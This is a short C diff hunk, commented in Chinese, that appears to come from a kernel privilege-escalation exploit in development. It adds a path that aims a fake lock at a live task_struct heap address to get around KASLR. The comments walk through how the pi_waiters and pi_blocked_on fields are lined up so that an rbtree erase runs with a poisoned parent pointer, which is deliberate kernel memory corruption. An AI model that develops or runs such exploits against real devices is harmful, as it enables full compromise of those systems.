@@ -2483,6 +2483,13 @@ static void stamp_waiter(void)
          * 动机：KP1928 里 trylock 对我们按 g_stack_base 算出的地址报"页表未映射"
          * （FSC=0x06），说明这次泄漏的栈基指向已释放的栈 ⇒ 不能再依赖 g_stack_base 的绝对值。 */
         if (getenv("G12_PS_LK_INITPI")) lk = (uint64_t)g_text + (uint64_t)OFF_INIT_TASK + 0x8c8ULL;
+        /* ★A555: 静态符号地址在设备上不可用（A554：init_task+0x8c8 未映射，KASLR）
+         * ⇒ 改用**运行期活的 task_struct 堆指针**：lk = g_task + off。
+         * 选 0x8e0（pi_waiters.rb_node）：val=rb_node=0、owner槽=rb_leftmost=0、
+         * 而 lk+0x18 = task->pi_blocked_on ⇒ leftmost 正好读到我们的 waiter ⇒
+         * +0x304 比较 *(waiter+0x38)=lr 相等 ⇒ 走 +0x318 ⇒ 用毒值作 parent 进 erase。 */
+        if (getenv("G12_PS_LK_TASKREL") && g_task)
+            lk = (uint64_t)g_task + (uint64_t)strtoull(getenv("G12_PS_LK_TASKREL"), NULL, 0);
         /* ★A523: lk=bits+0x10 ⇒ mirror 全字段落在第二块(outp, bits+0x10..0x30)：
          *   wait_lock bits+0x10(fs+0x10=0, 低32=0 ⇒ trylock 必成功, owner字段=0)
          *   rb_root   bits+0x20(0)  leftmost bits+0x28(0)  owner bits+0x30(0)
